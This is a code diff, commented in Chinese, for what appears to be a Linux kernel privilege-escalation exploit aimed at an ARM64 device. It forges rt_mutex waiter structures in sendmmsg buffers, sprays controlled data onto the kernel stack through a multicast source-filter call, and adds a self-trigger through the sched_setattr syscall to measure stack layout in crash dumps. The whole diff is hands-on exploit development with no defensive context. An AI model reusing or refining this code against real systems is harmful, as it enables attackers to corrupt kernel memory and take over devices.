@@ -1759,6 +1759,20 @@ static void stamp_waiter(void)
               uint64_t _w = (_sv && _sv[0]) ? (uint64_t)strtoull(_sv, NULL, 0) : 0xDEADBEEF00000000ULL;
               if (_o >= 0 && _o <= 120) *(uint64_t *)(nm + _o) = _w;
           } }
+        if (getenv("G12_SM_REAL")) {   /* \u2605A202: 按设备真实布局写（waiter = nm+0x40）：
+                                        * tree_entry@0/1/2, pi_tree@3/4/5 = 0, task@6(0x30), lock@7(0x38) */
+            uint64_t _pc  = getenv("G12_SM_PC")    ? (uint64_t)strtoull(getenv("G12_SM_PC"), NULL, 0)    : g_pc;
+            uint64_t _rt  = getenv("G12_SM_RIGHT") ? (uint64_t)strtoull(getenv("G12_SM_RIGHT"), NULL, 0) : g_right;
+            uint64_t _lk  = getenv("G12_SM_LOCK")  ? (uint64_t)strtoull(getenv("G12_SM_LOCK"), NULL, 0)  : g_lock;
+            uint64_t _tk  = getenv("G12_SM_TASK")  ? (uint64_t)strtoull(getenv("G12_SM_TASK"), NULL, 0)  : g_task;
+            memset(nm, 0, sizeof nm);
+            nm[0] = 2; nm[1] = 0;
+            *(uint64_t *)(nm + 0x40) = _pc;    /* word0 tree_entry.__rb_parent_color */
+            *(uint64_t *)(nm + 0x48) = _rt;    /* word1 rb_right (child) */
+            *(uint64_t *)(nm + 0x50) = 0;      /* word2 rb_left  */
+            *(uint64_t *)(nm + 0x70) = _tk;    /* word6 task     */
+            *(uint64_t *)(nm + 0x78) = _lk;    /* word7 lock     */
+        }
         mm[0].msg_hdr.msg_name = nm; mm[0].msg_hdr.msg_namelen = 128;
         s2=socket(AF_INET,SOCK_DGRAM,0);
         r2=sendmmsg(s2,mm,2,0);
@@ -1793,6 +1807,10 @@ static void stamp_waiter(void)
     }
     *(uint16_t *)(buf + 0x08) = AF_INET;    /* gsr_group family  */
     *(uint16_t *)(buf + 0x88) = AF_INET;    /* gsr_source family */
+    /* ★A201: gsr_source.sin_addr(0x8c) 必须非 0 —— 否则 ip_mc_source() 在
+     * **拷贝之前** 就返回 -EADDRNOTAVAIL(99)，264B 永远不会落到内核栈上。
+     * （g_right=0 时 0x88 处被写成 0，正是本轮 stamp ret=-99 的原因） */
+    *(uint32_t *)(buf + 0x8c) = htonl(0x7f000001UL);
 
     *(uint64_t *)(buf + STAMP_OFF(W_PC))    = g_pc;
     *(uint64_t *)(buf + STAMP_OFF(W_RIGHT)) = g_right;
@@ -2145,6 +2163,17 @@ static void *w_thr(void *a)
             int _i; for (_i = 0; _i < 6; _i++) { const char *_e = getenv(_wn[_i]);
                 if (_e && _e[0]) g_sig_payload[13 + _i] = strtoull(_e, NULL, 0); } } }
         raise(SIGUSR1);                             /* handler 改 vregs → 返回触发 rt_sigreturn */
+        if (getenv("G12_SELF_TRIG")) {              /* ★A200: 由 W **自己** 触发链 ⇒ 崩溃 dump 的是 W 的栈，
+                                                     *         可直接量出 pt_regs/喷涂 与 rt_waiter 的几何关系 */
+            struct { unsigned int size, policy; unsigned long long flags; int nice; unsigned int priority;
+                     unsigned long long rt, dl, period; } _sa;
+            memset(&_sa, 0, sizeof _sa);
+            _sa.size = (unsigned int)sizeof _sa; _sa.policy = 3; _sa.nice = 19;
+            { char _b[64]; snprintf(_b, sizeof _b, "spray-applied base=%#lx", (unsigned long)g_stack_base); mark(_b); }
+            errno = 0;
+            { long _rr = syscall(274, tid_of(), &_sa, 0);
+              char _b[96]; snprintf(_b, sizeof _b, "self-trig ret=%ld errno=%d", _rr, errno); mark(_b); }
+        }
         if (getenv("G12_SIG_SPIN")) {               /* \u2605A194: pause() 是 syscall ⇒ 会重压 pt_regs 冲掉喷涂 */
             g_w_stamped = 1; __sync_synchronize();
             for (;;) __asm__ __volatile__("yield" ::: "memory");
